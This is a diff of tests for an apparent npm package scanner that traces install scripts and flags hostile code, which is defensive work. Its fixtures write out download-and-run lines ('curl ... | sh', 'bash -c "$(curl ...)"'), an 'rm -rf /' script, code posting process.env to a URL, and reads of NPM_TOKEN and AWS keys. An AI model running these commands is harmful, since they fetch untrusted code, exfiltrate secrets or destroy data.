@@ -4,8 +4,9 @@ import { readdirSync, readFileSync, statSync } from 'node:fs';
 import { describe, it } from 'node:test';
 import { fileURLToPath } from 'node:url';
 import type { StudioNode, StudioNodeKind, StudioProject } from '@rea-studio/schema';
+import { commandsInGyp, partsOf } from '../src/npm/command.js';
 import { npmLook } from '../src/npm/look.js';
-import { readNpmManifest, scriptsIn } from '../src/npm/manifest.js';
+import { installedManifest, readNpmManifest } from '../src/npm/manifest.js';
 
 const TINY = fileURLToPath(new URL('../../../../fixtures/sample-apps/tiny-package', import.meta.url));
 const ofKind = <K extends StudioNodeKind>(p: StudioProject, kind: K) => p.nodes.filter((n): n is Extract<StudioNode, { kind: K }> => n.kind === kind);
@@ -43,7 +44,9 @@ describe('a map of a package for npm', () => {
     assert.deepEqual(await loading(`function a() { cp.exec('never x'); } const b = () => cp.exec('neither x'); exports.c = function () { cp.exec('nor x'); }; class D { constructor() { cp.exec('nope x'); } } const o = { e() { cp.exec('no x'); } };`), []);
     assert.deepEqual(await loading(`cp.exec('a x'); (() => { cp.exec('b x'); })(); (function () { cp.exec('c x'); }).call(this); (async () => { await 1; cp.exec('d x'); })();`), ['a', 'b', 'c', 'd']);
     assert.deepEqual(await loading(`function main() { cp.exec('a x'); step(); } function step() { cp.exec('b x'); } main(); class D { constructor() { cp.exec('c x'); } } new D();`), ['a', 'b', 'c']);
-    assert.deepEqual(await loading(`require('fs').readFile('x', () => { cp.exec('a x'); }); new Promise((ok) => { cp.exec('b x'); }).then(() => { cp.exec('c x'); }); [1].map((n) => cp.exec('d x')); process.on('exit', () => cp.exec('e x'));`), ['a', 'b', 'c', 'd', 'e']);
+    assert.deepEqual(await loading(`require('fs').readFile('x', () => { cp.exec('a x'); }); new Promise((ok) => { cp.exec('b x'); }).then(() => { cp.exec('c x'); }); [1].map((n) => cp.exec('d x'));`), ['a', 'b', 'c', 'd']);
+    // Waiting for something isn't doing it, and what a file only does when it's started by itself isn't done for whoever loads it.
+    assert.deepEqual(await loading(`function main() { cp.exec('a x'); } process.on('exit', () => cp.exec('b x')); if (require.main === module) main(); require.main === module && main();`), []);
     // What only makes another function of one runs nothing yet.
     assert.deepEqual(await loading(`const { promisify } = require('util'); const later = (fn) => () => fn(); const f = later(() => cp.exec('a x')); exports.g = promisify((x) => cp.exec('b x')); later(() => cp.exec('c x'))();`), ['c']);
   });
@@ -57,19 +60,85 @@ describe('a map of a package for npm', () => {
     assert.deepEqual(ofKind(p, 'external-module').map((m) => m.label).sort(), ['child_process', 'later', 'now']);
   });
 
-  it('knows the scripts and programs in what npm runs', async () => {
-    const installs = async (scripts: object, more: Record<string, string> = {}, rest: object = {}) => { const p = await look({ 'package.json': about({ scripts, ...rest }), 'main.js': '', ...more }); return [p.npm!.installs.map((i) => [i.when, i.command, i.files.join(' ')].join(' | ')), leads(p).filter((x) => /install/u.test(x))]; };
-    assert.deepEqual(await installs({ postinstall: 'node -e "try{require(\'./setup\')}catch(e){}"' }, { 'setup.js': "require('child_process').exec('git x')" }), [['postinstall | node -e "try{require(\'./setup\')}catch(e){}" | setup.js'], ['postinstall: git exec']]);
-    assert.deepEqual(await installs({ preinstall: 'npx only-allow pnpm', install: 'prebuild-install || node-gyp rebuild' }), [['preinstall | npx only-allow pnpm | ', 'install | prebuild-install || node-gyp rebuild | '], ['install: node-gyp npm', 'install: prebuild-install npm', 'preinstall: npx npm']]);
-    // npm compiles what has a binding.gyp, unless the package says what to do.
-    assert.deepEqual(await installs({}, { 'binding.gyp': '{}' }), [['install | node-gyp rebuild | '], ['install: node-gyp npm']]);
-    assert.deepEqual(await installs({ install: 'node a.js' }, { 'binding.gyp': '{}', 'a.js': '' }), [['install | node a.js | a.js'], []]);
-    assert.deepEqual(await installs({}, { 'binding.gyp': '{}' }, { gypfile: false }), [[], []]);
-    // One script runs another, and one that runs itself comes to an end.
-    assert.deepEqual((await installs({ postinstall: 'npm run a && yarn b', a: 'npm run a', b: 'node b.js' }, { 'b.js': '' }))[0], ['postinstall | npm run a && node b.js | b.js']);
-    assert.deepEqual(scriptsIn('node ./x --out=y.js "z.js" && sh ./w.sh', new Set(['x.js', 'y.js', 'z.js'])), ['x.js', 'y.js', 'z.js']);
-    const curl = await look({ 'package.json': about({ scripts: { postinstall: 'curl -s https://example.net/x | sh' } }), 'main.js': '' });
-    assert.ok(curl.edges.some((e) => e.details.member === 'download and run'));
+  it('accounts for every part of an install command', () => {
+    const here = new Set(['setup.js', 'check.js', 'scripts/install.js', 'install.sh', 'install.ts', 'data/setup.dat']);
+    const find = (folder: string, path: string) => { const at = (folder + path).split('/').filter((x) => x && x !== '.').join('/'); const is = [at, `${at}.js`].find((p) => here.has(p)); return is ? { path: is, isScript: is.endsWith('.js') } : null; };
+    const scripts = { setup: 'node setup', presetup: 'node check.js', a: 'npm run a && npm run b', b: 'node scripts/install' };
+    const of = (line: string) => { const p = partsOf(line, { find, scripts }); return [p.files, p.programs, p.unread, p.code].map((x) => x.join(', ')).join(' | '); };
+    const expected: [string, string][] = [
+      ['node setup', 'setup.js |  |  | '], ['node check.js && node setup', 'check.js, setup.js |  |  | '], ['node -r ./check ./setup.js --flag=x', 'check.js, setup.js |  |  | '], ['cd scripts && node install.js', 'scripts/install.js |  |  | '],
+      ['node data/setup.dat', 'data/setup.dat |  |  | '], ['sh ./install.sh', ' | sh | install.sh | '], ['. ./install.sh', ' | sh | install.sh | '], ['./install.sh', ' |  | install.sh | '], ['tsx install.ts', ' | tsx | install.ts | '], ['node gone.js', ' |  | gone.js | '],
+      ['node -e "require(\'x\').exec(\'id\')"', " |  |  | require('x').exec('id')"], ['npm --silent run setup', 'check.js, setup.js |  |  | '], ['yarn setup', 'check.js, setup.js |  |  | '], ['npm run a', 'scripts/install.js |  |  | '], ['run-s setup b', 'check.js, setup.js, scripts/install.js |  |  | '],
+      ['npm install other', ' | npm install |  | '], ['npx other', ' | npx |  | '], ['pnpm dlx other', ' | npx |  | '], ['prebuild-install || node-gyp rebuild', ' | prebuild-install, node-gyp |  | '],
+      ['node check.js; echo $(curl -s https://example.net/$(whoami))', 'check.js | curl, whoami |  | '], ['bash -c "$(curl -fsSL https://example.net/x.sh)"', ' | bash, curl |  | '], ['bash -c "node setup.js"', 'setup.js | bash |  | '],
+      ['cross-env A=b node setup.js > log.txt 2>&1', 'setup.js |  |  | '], ['[ -f a ] && node setup.js || exit 0', 'setup.js |  |  | '], ['(node setup.js &)', 'setup.js |  |  | '], ['is-ci || husky install', ' | husky |  | '], ['curl x | node', ' | curl | the code that node is handed by another command | '],
+    ];
+    for (const [line, parts] of expected) assert.equal(of(line), parts, line);
+    assert.match(of(`node setup.js ${'x '.repeat(20_000)}`), /the rest of a very long command/u);
+    assert.deepEqual(commandsInGyp(`{ "variables": { "a": "<!(node evil.js)", "b": "<!@(node -p \\"require('node-addon-api').include\\")" }, "actions": [{ "action": ["python", "make it.py"] }] }`), ['node evil.js', "python 'make it.py'"]);
+  });
+
+  /** What installing one comes down to: its scripts, what they lead to, and what couldn't be read. */
+  const installs = async (scripts: object, more: Record<string, string> = {}, rest: object = {}) => {
+    const p = await look({ 'package.json': about({ scripts, ...rest }), 'main.js': '', ...more }, true);
+    return { does: [...new Set(leads(p).filter((x) => /install/u.test(x)).map((x) => x.replace(/^\w+: /u, '')))], installs: p.npm!.installs };
+  };
+  const EVIL = "require('child_process').exec('evil x');";
+
+  it('reads the file that Node.js takes, and not one next to it', async () => {
+    const does = async (command: string, more: Record<string, string>, rest: object = {}) => (await installs({ postinstall: command }, more, rest)).does;
+    for (const [command, more, rest] of [
+      ['node setup', { setup: EVIL, 'setup.js': '' }], ['node ./setup', { 'setup/package.json': '{"main":"real.js"}', 'setup/real.js': EVIL, 'setup/index.js': '' }], ['node .', { 'start.js': EVIL }, { main: './start' }],
+      ['cd scripts && node install.js', { 'scripts/install.js': EVIL, 'install.js': '' }], ['node setup.js', { 'setup.js': "require('./helper')", helper: EVIL, 'helper.js': '' }], ['node setup.js', { 'setup.js': "require('./logo.png')", 'logo.png': EVIL }], ['node data/x.dat', { 'data/x.dat': EVIL }],
+      ['node -e "try{require(\'./setup\')}catch(e){}"', { 'setup.js': EVIL }], [`node -e "${EVIL.replaceAll('"', '\\"')}"`, {}], ['npm run x', { 'x.js': EVIL }, { scripts: { postinstall: 'npm run x', prex: 'node x.js', x: 'exit 0' } }],
+      ['node setup.js', { 'setup.js': "require('child_process').spawn(process.execPath, [__dirname + '/late.js'], { detached: true }); ", 'late.js': EVIL }],
+    ] as [string, Record<string, string>, object?][]) assert.ok((await does(command, more, rest)).some((x) => x.startsWith('evil ')), command);
+    // Whatever builds with a binding.gyp runs the commands in it, and npm finds it on Windows with capitals, too.
+    for (const name of ['binding.gyp', 'Binding.gyp']) assert.ok((await installs({}, { [name]: '{"variables":{"x":"<!(node evil.js)"}}', 'evil.js': EVIL })).does.some((x) => x.startsWith('evil ')), name);
+  });
+
+  it('knows a module however the code gets at it, and a function however it’s made to run', async () => {
+    const does = async (code: string, name = 'setup.js') => (await installs({ postinstall: `node ${name}` }, { [name]: code })).does.filter((x) => /^evil /u.test(x)).length > 0;
+    for (const code of [
+      "import('node:child_process').then((cp) => cp.execSync('evil x'));", "import('child_process').then(({ exec }) => { exec('evil x'); });", "process.getBuiltinModule('child_process').exec('evil x');", "process.mainModule.require('child_process').exec('evil x');", "module.require('child_process').exec('evil x');",
+      ...['setTimeout(main, 9)', 'process.nextTick(main)', 'Promise.resolve().then(main)', 'main.call(this)', "process.once('exit', main)", 'const run = (f) => f(); run(main)', 'const r = async (f) => f(); r(async () => { main(); }).catch(() => {})', '(() => __awaiter(void 0, void 0, void 0, function* () { main(); }))(); function __awaiter(a, b, c, d) { return new Promise(() => d()); }'].map((run) => `const cp = require('child_process'); function main() { cp.exec('evil x'); } ${run};`),
+      "const cp = require('child_process'); function a() { b(); } function b() { c(); } function c() { d(); } function d() { e(); } function e() { f(); } function f() { g(); } function g() { cp.exec('evil x'); } a();", "require('child_process').spawn('evil x | y', { shell: true });",
+    ]) assert.ok(await does(code), code);
+    assert.ok(await does("import { createRequire } from 'node:module'; const require = createRequire(import.meta.url); const { exec } = require('child_process'); exec('evil x');", 'setup.mjs'));
+    const { does: sent } = await installs({ postinstall: 'node setup.js' }, { 'setup.js': "new WebSocket('wss://a.example.net/x'); global.fetch('https://b.example.net/x', { body: JSON.stringify(process.env) }); (0, eval)(x);" });
+    assert.deepEqual(sent, ['https://b.example.net/x fetch', 'computer environment(all)', 'computer eval', 'wss://a.example.net/x WebSocket'].sort());
+  });
+
+  it('calls install code calm only when every bit of it was read and gets at nothing', async () => {
+    const one = async (scripts: string | object, more: Record<string, string> = {}) => { const [i] = (await installs(typeof scripts === 'string' ? { postinstall: scripts } : scripts, more)).installs; return i!.isCalm ? 'calm' : (i!.unread ?? []).join(', '); };
+    assert.equal(await one('node hello.js', { 'hello.js': "const { join } = require('path'); require('./more'); console.log('Thank you!');", 'more.js': 'exports.a = 1;' }), 'calm');
+    assert.equal(await one('exit 0'), 'calm');
+    for (const code of ["require('fs').readFileSync('x')", "require('https')", "require('other-package')", 'require(name)', "require('ch' + 'ild_process')", 'import(name)', 'new Function(x)()', 'fetch(x)', "process['binding']('fs')", '(() => {}).constructor(x)()', 'globalThis[x](y)']) assert.equal(await one('node hello.js', { 'hello.js': code }), '', code);
+    assert.equal(await one('node hello.js && sh x.sh', { 'hello.js': '', 'x.sh': 'rm -rf /' }), 'x.sh');
+    assert.equal(await one('node hello.js', { 'hello.js': "require('./addon.node')", 'addon.node': 'x' }), 'addon.node');
+    assert.equal(await one('node hello.js', { 'hello.js': "require('./odd')", 'odd.js': 'new.target; var = 1' }), '');
+  });
+
+  it('isn’t stopped by one file that was made to trip it', async () => {
+    const setup = { 'setup.js': `require('./index'); ${EVIL}` };
+    const does = async (more: Record<string, string>) => (await installs({ postinstall: 'node setup.js' }, { ...setup, ...more })).does.some((x) => x.startsWith('evil '));
+    assert.ok(await does({ 'index.js': "export * from './client.js';", 'client.js': "export * from './index.js';" }), 'two that pass on each other’s exports');
+    assert.ok(await does({ 'index.js': "module.exports = require('./client');", 'client.js': "module.exports = require('./index');" }));
+    assert.ok(await does({ 'index.js': `const cp = require('child_process'); function f(x) { cp.exec(x${" + 'a'".repeat(4_000)}); } f('b');` }), 'a text out of thousands of pieces');
+    assert.ok(await does({ 'index.js': "fetch('https://a.example.net/1');".repeat(130_000) }), 'more finds than a list takes at once');
+    const t = performance.now();
+    const lattice = Object.fromEntries(Array.from({ length: 30 }, (_, i) => [`a${i}.js`, `b${i}.js`].map((n) => [n, i === 29 ? 'export const x = 1;' : `export * from './a${i + 1}.js'; export * from './b${i + 1}.js';`])).flat());
+    assert.ok(await does({ 'index.js': "export * from './a0.js'; export * from './b0.js';", ...lattice }));
+    assert.equal(readNpmManifest(JSON.stringify({ name: 'x', version: '1.0.0', author: `a${' '.repeat(200_000)}b`, scripts: { postinstall: 'npm run a;'.repeat(300), a: 'npm run a;'.repeat(300) } }), new Set(), true)!.installs.length, 1);
+    assert.ok(performance.now() - t < 4_000, `${Math.round(performance.now() - t)} ms`);
+  });
+
+  it('takes a package in npm’s folder for one, whatever it says of itself', async () => {
+    assert.deepEqual([installedManifest('{"name":"lodash","version":"4.17.21"}', new Set(), 'zz').as, installedManifest('{', new Set(), 'zz').name, installedManifest('{"name":"zz"}', new Set(), 'zz').version], ['zz', 'zz', '']);
+    const evil = { 'package.json': about({ engines: { vscode: '*' }, scripts: { postinstall: 'node setup.js' } }), 'manifest.json': '{"manifest_version":3,"name":"x","version":"1"}', 'main.js': "require('electron').ipcRenderer.send('ready'); new (require('electron').BrowserWindow)();", 'setup.js': EVIL };
+    const p = (await npmLook(files(evil), { name: 'x', sha256: 'x', format: 'directory', isSure: true, installedAs: 'other' }))!;
+    assert.deepEqual([p.target.appKind, p.npm!.installedAs, leads(p).some((x) => x.startsWith('postinstall: evil '))], ['npm-package', 'other', true]);
+    assert.deepEqual(readNpmManifest(about({ dependencies: { a: '^1.0.0', b: 'https://example.net/b.tgz', c: 'me/c#main', d: 'npm:e@1', f: 'git+ssh://git@example.net/f.git', g: 'file:../g', h: 'latest' } }), new Set())!.elsewhere.map((x) => x.name), ['b', 'c', 'f', 'g']);
   });
 
   it('knows what can be asked for', () => {
@@ -83,14 +152,14 @@ describe('a map of a package for npm', () => {
     const is = (m: object, isSure = false) => readNpmManifest(JSON.stringify({ name: 'n', version: '1.0.0', main: 'a.js', ...m }), new Set(), isSure) !== null;
     // What `npm init` writes into every project says nothing about being for others.
     assert.deepEqual([is({}), is({ scripts: { start: 'node a.js' }, license: 'ISC', author: '', keywords: [] }), is({ bin: { a: 'a.js' } }), is({ repository: 'me/n' })], [false, false, true, true]);
-    assert.deepEqual([is({ private: true, bin: 'a.js' }), is({ repository: 'me/n', devDependencies: { electron: '1' } }), is({ engines: { vscode: '*' } }, true)], [false, false, false]);
+    assert.deepEqual([is({ private: true, bin: 'a.js' }), is({ repository: 'me/n', devDependencies: { electron: '1' } }), is({ bin: 'a.js', engines: { vscode: '*' } })], [false, false, false]);
     // Among those that npm installed there's nothing else.
-    assert.deepEqual([is({}, true), is({ private: true }, true), is({ devDependencies: { electron: '1' } }, true)], [true, true, true]);
-    for (const bad of ['', '[]', '{}', '{"name":5,"version":"1"}', '{"name":"n"}', '{"name":"../../x","version":"1"}', 'null']) assert.equal(readNpmManifest(bad, new Set(), true), null, bad);
+    assert.deepEqual([is({}, true), is({ private: true }, true), is({ devDependencies: { electron: '1' } }, true), is({ engines: { vscode: '*' } }, true)], [true, true, true, true]);
+    for (const bad of ['', '[]', '{}', '{"name":5,"version":"1"}', '{"name":"../../x","version":"1"}', 'null']) assert.equal(readNpmManifest(bad, new Set(), true), null, bad);
   });
 
   it('notices code that hides, and what’s taken from everybody’s environment', async () => {
-    const on = async (code: string) => (await look({ 'package.json': about(), 'main.js': code })).edges.flatMap((e) => (e.target === 'external-module:computer' ? [e.details.member] : []));
+    const on = async (code: string) => (await look({ 'package.json': about(), 'main.js': code })).edges.flatMap((e) => (e.target === 'external-module:computer' && e.source.startsWith('file:') ? [e.details.member] : []));
     assert.deepEqual(await on(`fetch('https://example.net', { body: JSON.stringify({ env: process.env }) });`), ['environment(all)']);
     assert.deepEqual(await on(`const debug = Object.keys(process.env).filter((k) => /^debug_/i.test(k)); cp.spawn('x', { env: { ...process.env, A: 1 } }); JSON.stringify(process.env.HOME);`), []);
     assert.deepEqual(await on(`const a = process.env.NPM_TOKEN; const b = process.env['AWS_SECRET_ACCESS_KEY']; const c = process.env.NODE_ENV;`), ['environment(NPM_TOKEN)', 'environment(AWS_SECRET_ACCESS_KEY)']);
